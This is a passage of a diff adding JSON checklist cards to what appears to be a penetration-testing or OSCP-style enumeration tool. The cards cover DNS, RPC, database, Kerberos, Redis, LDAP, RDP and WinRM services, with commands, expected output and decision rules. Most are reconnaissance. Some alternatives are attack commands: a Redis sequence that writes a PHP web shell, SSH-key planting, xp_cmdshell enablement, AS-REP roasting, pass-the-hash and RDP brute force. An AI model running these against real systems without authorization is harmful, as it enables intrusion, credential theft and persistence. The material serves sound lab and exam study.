+    "cmd": "swaks --to user@domain.local --from attacker@domain.local --server $IP --body 'test'",
+    "explanation": "Send a real message through the server to confirm relaying and recipient handling",
+    "note": "This sends mail. Keep it inside your scope."
+   }
+  ],
+  "conditional": {
+   "when": "port 25 is open"
+  },
+  "ports": [
+   "25"
+  ]
+ },
+ {
+  "id": "v3-sa-10",
+  "phase": "Standalone: Service Enumeration",
+  "title": "DNS enumeration (53)",
+  "description": "If DNS is open, attempt zone transfers. Add discovered hostnames to /etc/hosts — virtual hosting means different content on the same IP.",
+  "commands": [
+   {
+    "cmd": "dig axfr @$IP domain.local",
+    "explanation": "Attempt the zone transfer. Use the real zone name, not the placeholder, or the failure means nothing"
+   },
+   {
+    "cmd": "dig @$IP -x $IP",
+    "explanation": "Reverse lookup of the target against itself, which sometimes names the host for free"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "dnsrecon",
+    "url": "https://github.com/darkoperator/dnsrecon"
+   },
+   {
+    "label": "fierce",
+    "url": "https://github.com/mschwager/fierce"
+   },
+   {
+    "label": "Nmap",
+    "url": "https://github.com/nmap/nmap"
+   }
+  ],
+  "kind": "check",
+  "objective": "Get the host and domain names this server knows about, above all by trying a zone transfer, since one successful transfer hands you the whole internal name map.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "DNS seen open in the scan",
+    "need": "scan"
+   },
+   {
+    "text": "The real zone name, taken from an NTLM info script, a certificate or an HTTP redirect - domain.local is a placeholder and a wrong zone name guarantees a failed transfer"
+   }
+  ],
+  "expected": "A successful transfer prints the full zone as a long list of records, SOA first, then A, CNAME, SRV and the rest. A refusal prints Transfer failed. or a response with no answer section. The reverse lookup either returns a PTR record naming the host or reports that none exists.",
+  "interpretation": "A failed transfer is the normal outcome and it is a finished result, not an error to retry with different tools. The one thing worth checking before you accept it is the zone name, because asking for a zone the server does not host fails in exactly the same way as a server that refuses transfers - if you are guessing the domain, you have not really tested this. When a transfer does succeed it is one of the best findings in recon: SRV records point at domain controllers and services, and the A records give you every hostname to put in /etc/hosts, which is often the step that makes a virtual-hosted web application appear. Subdomain brute-forcing is a different question and only pays off when you already know a real domain. The reverse lookup is cheap and occasionally hands you the hostname you needed for the /etc/hosts card. Whatever names you get here, write them into /etc/hosts before going back to the web service.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Transfer succeeded, or records recovered another way - put every name into /etc/hosts and rerun web enumeration by name"
+   },
+   {
+    "set": "done_none",
+    "when": "Transfer refused against the correct zone name and the reverse lookup is empty - COMPLETE, DNS is just resolving"
+   },
+   {
+    "set": "review",
+    "when": "Transfer failed and you are not sure the zone name is right - get the real domain from NTLM info or a certificate and retry once"
+   },
+   {
+    "set": "blocked",
+    "when": "No response at all on 53 - the port may be UDP-only or filtered"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "dig any @$IP domain.local",
+    "explanation": "Query broadly for records the server will volunteer when a transfer is refused",
+    "note": "Many servers answer ANY queries minimally now, so an empty result here is not evidence the zone is empty."
+   },
+   {
+    "cmd": "gobuster dns -d domain.local -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -r $IP:53",
+    "explanation": "Subdomain brute force, which is only worth running once you know a real domain name"
+   }
+  ],
+  "conditional": {
+   "when": "port 53 is open on TCP or UDP"
+  },
+  "ports": [
+   "53"
+  ]
+ },
+ {
+  "id": "v3-sa-11",
+  "phase": "Standalone: Service Enumeration",
+  "title": "RPC / RID cycling (111, 135)",
+  "description": "Linux RPC (111) is the portmapper and points at NFS and other RPC services. On Windows, user enumeration and RID cycling run over the SMB named pipes on 445 (the SAMR and LSARPC interfaces), with 135 as the endpoint mapper - so expect these commands to depend on 445 being open.",
+  "commands": [
+   {
+    "cmd": "rpcclient -U '' -N $IP -c 'enumdomusers'",
+    "explanation": "Ask for the account list in one shot. The fastest path when the null session is allowed"
+   },
+   {
+    "cmd": "nxc smb $IP -u '' -p '' --rid-brute",
+    "explanation": "RID cycling, which often still works when the bulk user-list call is refused",
+    "note": "Goes one identifier at a time, so it is slower and produces a lot of traffic. Reach for it when the direct call is denied."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "enum4linux-ng",
+    "url": "https://github.com/cddmp/enum4linux-ng"
+   },
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   }
+  ],
+  "guides": [
+   {
+    "label": "SMB Enumeration for Pentesting",
+    "url": "https://arnavtripathy98.medium.com/smb-enumeration-for-penetration-testing-e782a328bf1b"
+   },
+   {
+    "label": "AD Enumeration with rpcclient",
+    "url": "https://www.hackingarticles.in/active-directory-enumeration-rpcclient/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Get a list of real local or domain account names out of this host without a credential, by asking the Windows RPC interfaces directly or by walking RIDs.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "SMB or RPC seen open in the scan",
+    "need": "scan"
+   },
+   {
+    "text": "Target IP set",
+    "need": "target"
+   }
+  ],
+  "expected": "enumdomusers prints lines in the form user:[Administrator] rid:[0x1f4], one per account. RID cycling prints a numbered list pairing each RID with an account or group name. A refusal is an explicit NT_STATUS_ACCESS_DENIED. rpcinfo prints a table of program numbers, versions, protocols and service names.",
+  "interpretation": "NT_STATUS_ACCESS_DENIED from a null session is the expected answer on a current Windows host, and it is a complete result rather than a failure - record it and retry the instant you hold any credential, because the same commands with even a low-privilege account usually dump the full user list. When you do get names, separate the built-ins from the real accounts: Administrator, Guest, DefaultAccount and krbtgt tell you nothing, while a handful of human-looking names is the user list that feeds every credential attack on the box. Watch what the names imply about the host: domain accounts coming back from a supposedly standalone machine mean it is domain-joined and the AD cards apply. RID cycling is useful precisely because it works where the bulk enumeration call is blocked, since it asks about one identifier at a time; it is also slower and noisier, so run it when the direct call is refused rather than alongside it. On the Linux side, 111 is a different question entirely - it tells you which RPC services are registered, and an NFS entry there is your cue to go to the NFS card.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Real account names recovered - save them as your user list for spraying, SMB and web logins"
+   },
+   {
+    "set": "done_none",
+    "when": "Null session explicitly refused, or only built-in accounts returned - COMPLETE until you have a credential"
+   },
+   {
+    "set": "review",
+    "when": "Commands hang, or return an empty list without an access-denied message - that is untested, not clean"
+   },
+   {
+    "set": "blocked",
+    "when": "445 and 135 both filtered, or the connection resets - nothing to enumerate here"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "rpcclient -U '' -N $IP",
+    "explanation": "Interactive null session - useful for trying enumdomgroups, querydispinfo and lsaquery once a null bind works"
+   },
+   {
+    "cmd": "rpcinfo $IP",
+    "explanation": "List the RPC services registered on a Linux host. An NFS entry here sends you to the NFS card"
+   }
+  ],
+  "conditional": {
+   "when": "port 445 or 135 is open (Windows user enumeration), or port 111 is open (Linux RPC services)"
+  },
+  "ports": [
+   "135",
+   "111"
+  ]
+ },
+ {
+  "id": "v3-sa-12",
+  "phase": "Standalone: Service Enumeration",
+  "title": "MySQL / MSSQL / database enumeration (3306, 1433)",
+  "description": "Databases may allow remote login with default/weak credentials. MSSQL xp_cmdshell is an instant shell. MySQL UDF can lead to code execution.",
+  "commands": [
+   {
+    "cmd": "nmap -Pn --reason --script ms-sql-info,ms-sql-ntlm-info,ms-sql-empty-password -p 1433 $IP",
+    "explanation": "MSSQL instance, version, NTLM identity information and the empty-sa-password check in one pass"
+   },
+   {
+    "cmd": "nmap -Pn --reason --script mysql-enum,mysql-empty-password,mysql-vuln-cve2012-2122 -p 3306 $IP",
+    "explanation": "MySQL version, readable user list, blank-password check and the authentication-bypass issue"
+   },
+   {
+    "cmd": "nxc mssql $IP -u sa -p '' --local-auth",
+    "explanation": "Test the sa account with a blank password directly"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   },
+   {
+    "label": "Nmap",
+    "url": "https://github.com/nmap/nmap"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Impacket: MSSQL Exploitation",
+    "url": "https://www.hackingarticles.in/impacket-for-pentester-mssql-exploitation/"
+   },
+   {
+    "label": "MySQL Pentesting with Nmap",
+    "url": "https://www.hackingarticles.in/mysql-penetration-testing-nmap/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find out whether this database will accept a login you can guess or already hold, and if it will, whether that login reaches command execution or just data.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A database port seen open in the scan",
+    "need": "scan"
+   },
+   {
+    "text": "Any credential found elsewhere on the box - database passwords usually come out of a web application's configuration file",
+    "need": "target"
+   }
+  ],
+  "expected": "The MSSQL scripts print an ms-sql-info block with instance name, version number and whether an empty sa password was accepted. The MySQL scripts print the version, a user list where readable, and a verdict on the blank-password and auth-bypass checks. NetExec prints a success marker or an explicit login failure per attempt.",
+  "interpretation": "A database port being open does not mean the database is reachable as a service you can log into - MySQL bound to localhost, reached only through a tunnel, still refuses a remote login, and you will see either a connection refusal or a message saying this host is not allowed to connect. That second message is informative: the credential may be fine and only the source address wrong. Blank sa and blank root passwords do still appear on deliberately vulnerable machines, so the checks are worth the thirty seconds, but the realistic path is a credential you have already read out of a configuration file on the web service, which is why this card is usually revisited rather than solved on the first pass. Once you are in, the two services diverge sharply. On MSSQL, command execution through the extended stored procedure is available only to a login with administrative rights, and enabling it changes server configuration, so it is both your fastest shell and your noisiest action - and the plain sa login is a SQL login, so forcing integrated Windows authentication will fail. On MySQL, you are reading data and hashes first; code execution is a longer path. Either way, dump the user and hash tables early, because database password hashes frequently crack to a password reused for the operating system account.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A login worked - dump users and hashes, and on MSSQL test whether the login can reach command execution"
+   },
+   {
+    "set": "done_none",
+    "when": "Blank and known credentials all refused with explicit login failures - COMPLETE, come back when you find a configuration file"
+   },
+   {
+    "set": "review",
+    "when": "Connection refused or the host is not allowed to connect - the service may be localhost-bound, so retry after a foothold or through a tunnel"
+   },
+   {
+    "set": "blocked",
+    "when": "The port is open but nothing speaks the protocol - re-fingerprint it, it may not be the database nmap guessed"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "impacket-mssqlclient sa:'<SA_PASSWORD>'@$IP",
+    "explanation": "Interactive MSSQL client with the sa password. sa is a SQL login, so do not force integrated Windows authentication - that switches to NTLM and fails. A domain SQL login is the variant shown in the second half of the line"
+   },
+   {
+    "cmd": "mysql -h $IP -u root -p",
+    "explanation": "Interactive MySQL login as root - try an empty password first"
+   },
+   {
+    "cmd": "mysql -h $IP -u root -e 'show databases; select user,authentication_string from mysql.user;'",
+    "explanation": "If root login works, list the databases and pull the user table and password hashes immediately",
+    "note": "Hashes recovered here are worth cracking mainly because the password is often reused for a system account."
+   },
+   {
+    "cmd": "EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; EXEC xp_cmdshell 'whoami';",
+    "explanation": "Inside an MSSQL session: enable and use the command-execution stored procedure",
+    "note": "Run inside a database session, not in your shell. It needs administrative rights on the instance and it changes server configuration, so note it in your report."
+   },
+   {
+    "cmd": "nxc_plus -t $IP --protocols mssql",
+    "explanation": "nxc_plus: test MSSQL credentials alongside the other protocols and suggest the follow-up client command",
+    "note": "Needs nxc_plus installed; see its own card."
+   }
+  ],
+  "conditional": {
+   "when": "port 3306, 1433 or another database port is open"
+  },
+  "ports": [
+   "1433"
+  ]
+ },
+ {
+  "id": "v3-sa-13",
+  "phase": "Standalone: Service Enumeration",
+  "title": "Kerberos enumeration (88)",
+  "description": "Kerberos on a standalone machine likely means it's domain-joined. Enumerate valid usernames via Kerberos — no credentials needed.",
+  "commands": [
+   {
+    "cmd": "kerbrute userenum -d domain.local --dc $IP /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt",
+    "explanation": "Confirm which usernames exist in the realm. No credential needed, and the negative is trustworthy once the realm is right",
+    "note": "Trim the wordlist. The ten-million-name list in this command is not an exam-timescale run."
+   },
+   {
+    "cmd": "impacket-GetNPUsers domain.local/ -dc-ip $IP -usersfile users.txt -no-pass",
+    "explanation": "AS-REP roasting: any account with pre-authentication disabled gives up a crackable hash with no credential at all"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "kerbrute",
+    "url": "https://github.com/ropnop/kerbrute"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
+  "guides": [
+   {
+    "label": "AD Recon: Kerberos User Bruteforce",
+    "url": "https://www.hackingarticles.in/ad-recon-kerberos-username-bruteforce/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Confirm whether this host is a domain controller and get a list of account names that really exist in the realm, without needing a credential.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "Kerberos seen open in the scan",
+    "need": "scan"
+   },
+   {
+    "text": "The correct realm name - take it from an NTLM info script, LDAP or a certificate, because a wrong realm makes every username look invalid"
+   },
+   {
+    "text": "Your clock in step with the target's, since Kerberos refuses requests that are skewed"
+   }
+  ],
+  "expected": "kerbrute prints a VALID USERNAME line per account it confirms and a count at the end. The AS-REP check either prints hashes beginning $krb5asrep$ or reports, per user, that pre-authentication is enabled. Clock problems surface as KRB_AP_ERR_SKEW.",
+  "interpretation": "Kerberos username enumeration is reliable in both directions, which makes it one of the few enumeration steps whose negative result you can trust - but only if the realm name is right. Get the realm wrong and every name comes back invalid, which looks exactly like an empty domain; that is the failure mode to rule out first. Two errors are worth telling apart from a real negative: a clock-skew error means fix time sync and rerun, and a principal-unknown error on the realm itself means the realm string is wrong, not that the accounts are absent. Note that on these commands the target is the domain controller, so the host address and the DC address are the same thing here - on the AD set, point domain queries at $DC_IP rather than at whichever host you are working. The AS-REP check is worth running on every user list you have because it needs no credential at all: an account with pre-authentication disabled hands over a crackable hash for nothing. Accounts with pre-authentication enabled are reported individually, and a list of those is a complete, clean result. Keep the wordlist proportionate - a ten-million-name list against one KDC is not an exam-timescale operation, so trim it to something plausible.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Valid usernames confirmed, or AS-REP hashes obtained - start cracking and spraying with the names you have"
+   },
+   {
+    "set": "done_none",
+    "when": "Enumeration ran against the correct realm and confirmed nothing, and every account has pre-authentication enabled - COMPLETE"
+   },
+   {
+    "set": "review",
+    "when": "Everything invalid, or principal-unknown errors - the realm name is the suspect, verify it and run once more"
+   },
+   {
+    "set": "blocked",
+    "when": "KRB_AP_ERR_SKEW or no response from the KDC - fix time sync and name resolution first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nmap -Pn --reason -p 88 --script krb5-enum-users --script-args krb5-enum-users.realm='domain.local' $IP",
+    "explanation": "NSE equivalent of the username check, for when kerbrute is not installed"
+   },
+   {
+    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $IP",
+    "explanation": "List accounts with a registered SPN - the Kerberoastable ones. Needs a valid credential",
+    "note": "Needs a working credential, so this is the step you come back to, not the one you start with."
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u user -p 'password'",
+    "explanation": "nxc_plus with a credential - roasting, delegation and directory collection in one run",
+    "note": "Needs nxc_plus installed; see its own card."
+   }
+  ],
+  "conditional": {
+   "when": "port 88 is open, which means the host is a KDC and the box is domain-joined rather than truly standalone"
+  },
+  "install": "kerbrute is a standalone Go binary from https://github.com/ropnop/kerbrute and is not part of a stock Kali install.",
+  "ports": [
+   "88"
+  ]
+ },
+ {
+  "id": "v3-sa-14",
+  "phase": "Standalone: Service Enumeration",
+  "title": "Redis / Memcached / unusual services",
+  "description": "Uncommon services are often the intended attack vector. Redis without auth = file write = webshell or SSH key. Always research any unfamiliar port.",
+  "commands": [
+   {
+    "cmd": "nc $IP '<PORT>'",
+    "explanation": "Connect raw to the unknown port. Send a newline, an HTTP request, anything - an error message is a fingerprint"
+   },
+   {
+    "cmd": "searchsploit '<service-name>'",
+    "explanation": "Search the local exploit database for the product and version you identified"
+   },
+   {
+    "cmd": "redis-cli -h $IP info",
+    "explanation": "Redis: if info returns a version block, there is no authentication and you have full access"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Nmap",
+    "url": "https://github.com/nmap/nmap"
+   },
+   {
+    "label": "nuclei",
+    "url": "https://github.com/projectdiscovery/nuclei"
+   }
+  ],
+  "kind": "check",
+  "objective": "Identify what an unfamiliar port actually is, and in the case of Redis, whether it will take commands without authentication.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A port scan with at least one unidentified or unusual service",
+    "need": "scan"
+   },
+   {
+    "text": "Target IP set",
+    "need": "target"
+   }
+  ],
+  "expected": "A raw connection either prints a banner immediately, waits silently for input, or is closed by the server. searchsploit prints a two-column table of exploit titles and paths, or Exploits: No Results. An unauthenticated Redis answers the info command with a block beginning # Server and a redis_version line.",
+  "interpretation": "On these machines the unusual port is very often the intended route, so an unidentified service deserves more of your attention than a familiar one, not less. Silence on a raw connection does not mean nothing is there - plenty of services wait for the client to speak first, so send a newline, then a plain HTTP request, then any string, and watch what comes back; an error message is itself a fingerprint. Once you have a product and version, searchsploit it, and search the version string as text too, because the local database misses application-specific issues. For Redis specifically, the decider is the response to info: a version block means no authentication and you effectively own the data store, whereas NOAUTH Authentication required means it is configured and you need a password. Be deliberate about the write primitives below. They turn a read into a change on the target - they overwrite the server's persistence settings and write a file of your choosing - so they are noisy, they can break the service for you, and they only work if the account running Redis can write to the directory you pick and you know the real path. The key-writing variant as written only sets the destination; you still have to put the key material into a value and trigger a save for anything to land on disk.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Service identified and either unauthenticated or exploitable - work the specific path it opens"
+   },
+   {
+    "set": "done_none",
+    "when": "Service identified, authentication required or current version with no known issue - COMPLETE, note it and move on"
+   },
+   {
+    "set": "review",
+    "when": "The port answers but you cannot identify it - keep probing by hand, an unknown service is not a cleared service"
+   },
+   {
+    "set": "blocked",
+    "when": "The connection is refused or reset immediately every time - recheck the port and the host state"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "redis-cli -h $IP config set dir /var/www/html && redis-cli -h $IP config set dbfilename shell.php && redis-cli -h $IP set test '<?php system($_GET[\"cmd\"]); ?>' && redis-cli -h $IP save",
+    "explanation": "Redis: repoint persistence at a web root and save a PHP file through it",
+    "note": "This writes to the target and changes server configuration. It needs the real web root and a Redis process that can write there; the wrong path just errors."
+   },
+   {
+    "cmd": "redis-cli -h $IP config set dir /root/.ssh && redis-cli -h $IP config set dbfilename authorized_keys",
+    "explanation": "Redis: repoint persistence at an SSH directory in preparation for writing key material",
+    "note": "As written this only sets the output directory and filename - you still need to store the public key as a value and trigger a save for anything to be written. Also changes server configuration."
+   }
+  ],
+  "conditional": {
+   "when": "the scan shows a port nmap could not confidently fingerprint, or a service you do not recognise such as Redis or Memcached"
+  },
+  "ports": [
+   "6379"
+  ]
+ },
+ {
+  "id": "v3-sa-14a",
+  "phase": "Standalone: Service Enumeration",
+  "title": "LDAP enumeration (389, 636)",
+  "description": "LDAP on standalone boxes indicates directory services or domain-joined systems. Check for anonymous bind — often leaks users, groups, and sometimes passwords in description fields.",
+  "commands": [
+   {
+    "cmd": "ldapsearch -x -H ldap://$IP -b '' -s base namingContexts",
+    "explanation": "Get the real base DN. Always the first LDAP command, because every later query depends on it"
+   },
+   {
+    "cmd": "ldapsearch -x -H ldap://$IP -b 'DC=domain,DC=local' '(objectClass=person)' sAMAccountName description memberOf",
+    "explanation": "Dump users with their descriptions and group memberships over an anonymous bind. Substitute the DN you just retrieved"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "windapsearch",
+    "url": "https://github.com/ropnop/windapsearch"
+   },
+   {
+    "label": "ldapdomaindump",
+    "url": "https://github.com/dirkjanm/ldapdomaindump"
+   },
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: AD & Pivoting",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-active-directory-and-pivoting-cheat-sheet-af42c46fd67b"
+   },
+   {
+    "label": "AD User Enumeration Guide",
+    "url": "https://www.hackingarticles.in/active-directory-user-enumeration-a-comprehensive-guide/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish whether this directory service will answer without credentials, and if so pull the user, group and computer objects - including anything left in a description field.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "LDAP seen open in the scan",
+    "need": "scan"
+   },
+   {
+    "text": "The real base DN, which the first command retrieves - do not guess it"
+   }
+  ],
+  "expected": "The naming-context query returns a short entry containing a line like namingContexts: DC=corp,DC=local. A successful object query returns one dn: block per object with the attributes you asked for underneath, and ends with a result: 0 Success line. A refusal typically reads result: 1 Operations error or an explicit insufficient-access message.",
+  "interpretation": "Run the naming-context query first and take the base DN from its answer, because every other query here uses a placeholder DN and a wrong DN produces an empty result that looks just like a locked-down server. Once you have the real DN, the thing that separates a finding from nothing is whether anonymous binding is permitted: modern Windows refuses it and answers with an operations error, which is a complete result and your cue to come back with a credential. Where it is allowed, read the description and comment style attributes carefully - a password left in a user's description is a recurring gift, and so is an account naming convention you can turn into a spraying list. Group membership tells you who is worth targeting. Watch for the detail that the search may silently cap at the server's size limit, so a result that stops at a round number is truncated rather than complete. Per the $IP and $DC_IP rule, these commands point at the host in front of you, which is right for a standalone target that is itself the directory server; if you are working the AD set, domain-wide LDAP queries belong against $DC_IP.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Objects returned - harvest usernames, group memberships and anything credential-shaped in the attributes"
+   },
+   {
+    "set": "done_none",
+    "when": "Anonymous bind explicitly refused and you hold no credential - COMPLETE for now, retry the moment you have one"
+   },
+   {
+    "set": "review",
+    "when": "Empty result with no error, or output that stops at a round number - check the base DN and the size limit before concluding"
+   },
+   {
+    "set": "blocked",
+    "when": "Cannot contact the LDAP server, or TLS negotiation fails on 636 - try the plain port and recheck the host"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "ldapsearch -x -H ldap://$IP -b 'DC=domain,DC=local' '(objectClass=*)' | grep -iE 'pass|pwd|secret'",
+    "explanation": "Pull everything and grep the attributes for password-shaped strings",
+    "note": "Potentially a very large transfer. Watch for a server size limit silently truncating it."
+   },
+   {
+    "cmd": "nmap -Pn --reason --script ldap-search,ldap-rootdse -p 389 $IP",
+    "explanation": "NSE equivalents - the root DSE and a generic search, useful as a quick confirmation"
+   },
+   {
+    "cmd": "ldapsearch -x -H ldap://$IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(objectClass=computer)' name operatingSystem",
+    "explanation": "With a credential: enumerate computers and their operating system versions",
+    "note": "Needs a working credential."
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u user -p 'password'",
+    "explanation": "nxc_plus with a credential against a domain controller - roasting, delegation and directory collection",
+    "note": "Needs nxc_plus installed; see its own card."
+   }
+  ],
+  "conditional": {
+   "when": "port 389 or 636 is open"
+  },
+  "ports": [
+   "389",
+   "636",
+   "3268"
+  ]
+ },
+ {
+  "id": "v3-sa-14b",
+  "phase": "Standalone: Service Enumeration",
+  "title": "RDP enumeration (3389)",
+  "description": "RDP means a Windows box. Read the pre-authentication NTLM information for the hostname, domain and build, then test any credential you hold. On genuinely old systems the NSE checks below cover MS12-020; BlueKeep (CVE-2019-0708) is a separate issue and is not what the ms12-020 script tests.",
+  "commands": [
+   {
+    "cmd": "nmap -Pn --reason --script rdp-enum-encryption,rdp-ntlm-info -p 3389 $IP",
+    "explanation": "Pre-authentication identity leak - hostname, NetBIOS and DNS domain, and the Windows build - plus the encryption level"
+   },
+   {
+    "cmd": "xfreerdp /v:$IP /u:user /p:password /clipboard /cert-ignore /dynamic-resolution",
+    "explanation": "Interactive logon with a credential, with the clipboard enabled and the certificate warning suppressed"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   },
+   {
+    "label": "Nmap",
+    "url": "https://github.com/nmap/nmap"
+   }
+  ],
+  "kind": "check",
+  "objective": "Pull the host, domain and OS identity that RDP leaks before authentication, and establish whether any credential you hold gives you an interactive desktop.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "RDP seen open in the scan",
+    "need": "scan"
+   },
+   {
+    "text": "A credential for the login step - there is no anonymous RDP session",
+    "need": "cred"
+   }
+  ],
+  "expected": "The NTLM info script prints a block with Target_Name, NetBIOS_Domain_Name, DNS_Computer_Name, DNS_Domain_Name and a Product_Version such as 10.0.17763. The encryption script reports the security layer and level. A successful client login opens a desktop; a failure returns an authentication error rather than a prompt loop.",
+  "interpretation": "The NTLM information is the real prize of unauthenticated RDP enumeration, and it is often the fastest way to learn the host's true name, its domain and its Windows build - put the names straight into /etc/hosts and note whether the DNS domain differs from the NetBIOS one, because a domain name here tells you the box is joined even if everything else looked standalone. Beyond that, there is no anonymous RDP enumeration: if network-level authentication is enforced you need a valid credential to get any further, so do not read a refused connection as a broken service. Be precise about the vulnerability checks. The script offered here tests MS12-020, which is old and almost never the route on a current exam machine, and it is a different issue from BlueKeep despite the two being constantly conflated - if your plan depends on either, verify the build number first. Pass-the-hash over RDP works only where the target permits restricted administrative logon, so a failure there is a target configuration answer, not a wrong hash. Finally, treat brute-forcing RDP as a last resort: it is slow, it is the easiest way to lock out the account you care about, and on these boxes the credential is nearly always lying in a share or a configuration file somewhere else.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Hostname, domain or build recovered, or a credential gives you a desktop - record the names and use the session"
+   },
+   {
+    "set": "done_none",
+    "when": "Scripts ran, nothing leaked beyond the encryption level, and you hold no credential - COMPLETE until you do"
+   },
+   {
+    "set": "review",
+    "when": "The client fails in a way that looks like a protocol or certificate problem rather than a rejected password - retry before deciding the credential is wrong"
+   },
+   {
+    "set": "blocked",
+    "when": "3389 filtered or the connection is dropped at negotiation - nothing more to do here"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "clip whoami /all",
+    "explanation": "Copies a command to your clipboard so you can paste it into the RDP session, which is handy when only outbound clipboard works"
+   },
+   {
+    "cmd": "xfreerdp /v:$IP /u:admin /pth:<NTLM_HASH> /clipboard /cert-ignore",
+    "explanation": "Pass-the-hash logon, which depends on the target allowing restricted administrative logon"
+   },
+   {
+    "cmd": "nmap -Pn --reason --script rdp-vuln-ms12-020 -p 3389 $IP",
+    "explanation": "NSE check for MS12-020 on genuinely old Windows. This is not the BlueKeep check",
+    "note": "Tests MS12-020 only. Do not read its output as a verdict on BlueKeep (CVE-2019-0708)."
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u user -p 'password' --protocols rdp",
+    "explanation": "nxc_plus: test RDP credentials - an admin marker means administrative access, a plain success means desktop access",
+    "note": "Needs nxc_plus installed; see its own card."
+   },
+   {
+    "cmd": "crowbar -b rdp -s $IP/32 -u admin -C /usr/share/wordlists/rockyou.txt -n 1",
+    "explanation": "RDP password brute force. Last resort only",
+    "note": "Fastest way to lock out the account you need. Keep the thread count at one, and prefer finding the password elsewhere."
+   }
+  ],
+  "conditional": {
+   "when": "port 3389 is open"
+  },
+  "ports": [
+   "3389"
+  ]
+ },
+ {
+  "id": "v3-sa-14c",
+  "phase": "Standalone: Service Enumeration",
+  "title": "WinRM enumeration (5985, 5986)",
+  "description": "WinRM gives PowerShell shells if you have valid credentials. Test every credential you find against WinRM — it's often the easiest shell on Windows.",
+  "commands": [
+   {
+    "cmd": "nmap -Pn --reason -sV -p 5985,5986 $IP",
+    "explanation": "Confirm WinRM is really listening and on which port"
+   },
+   {
+    "cmd": "nxc winrm $IP -u 'user' -p 'password'",
+    "explanation": "Test the credential. An admin marker means a privileged shell is available"
+   },
+   {
+    "cmd": "evil-winrm -i $IP -u 'user' -p 'password'",
+    "explanation": "Take the interactive PowerShell session"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "evil-winrm",
+    "url": "https://github.com/Hackplayers/evil-winrm"
+   },
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish whether a credential you hold gives you a PowerShell session on this host, which is usually the cleanest Windows shell available.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "WinRM seen open in the scan",
+    "need": "scan"
+   },
+   {
+    "text": "A credential - WinRM offers no anonymous enumeration whatsoever",
+    "need": "cred"
+   }
+  ],
